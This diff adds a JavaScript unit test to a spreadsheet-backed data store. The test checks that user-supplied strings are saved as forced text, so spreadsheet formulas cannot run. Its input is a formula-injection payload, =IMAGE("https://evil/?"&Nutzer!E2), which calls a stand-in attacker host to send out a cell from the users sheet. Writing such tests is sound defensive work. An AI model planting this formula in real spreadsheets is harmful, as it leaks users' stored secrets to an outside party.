@@ -64,6 +64,25 @@ test('missing sheet throws a clear error', () => {
   assert.throws(() => store.getUsers(), /Nutzer/);
 });
 
+test('non-empty strings are written as forced text (no formulas, no auto-conversion)', () => {
+  const sheets = emptySheets();
+  sheets.Nutzer.push(['', 'Anna', '', '', 'x']);
+  const ss = createFakeSpreadsheet(sheets);
+  const store = createSheetStore(ss);
+  store.addPoint({ id: 'p1', category_id: 'c1', from_user: 'Anna', to_user: 'Ben', amount: -2, reason: '=IMAGE("https://evil/?"&Nutzer!E2)', created_at: '2026-12-15T12:00:00.000Z' });
+  store.addCategory({ id: 'c2', name: '1/2', created_by: 'Anna', created_at: '2026-12-15T12:00:00.000Z' });
+  store.updateUser('Anna', { token: '+tok', password: '' });
+  const strings = ss.writes.filter((v) => typeof v === 'string' && v !== '');
+  assert.ok(strings.length > 0);
+  assert.ok(strings.every((v) => v.startsWith("'")), JSON.stringify(strings));
+  assert.ok(ss.writes.includes(-2), 'numbers stay numbers');
+  assert.ok(ss.writes.includes(''), 'empty strings are not prefixed');
+  // Gelesen wird der Originaltext.
+  assert.equal(store.getPoints()[0].reason, '=IMAGE("https://evil/?"&Nutzer!E2)');
+  assert.equal(store.getCategories()[0].name, '1/2');
+  assert.equal(store.getUsers()[0].token, '+tok');
+});
+
 test('end to end via handleRequest', () => {
   const sheets = emptySheets();
   sheets.Nutzer.push(['', 'Anna', '', '', 'geheim']);
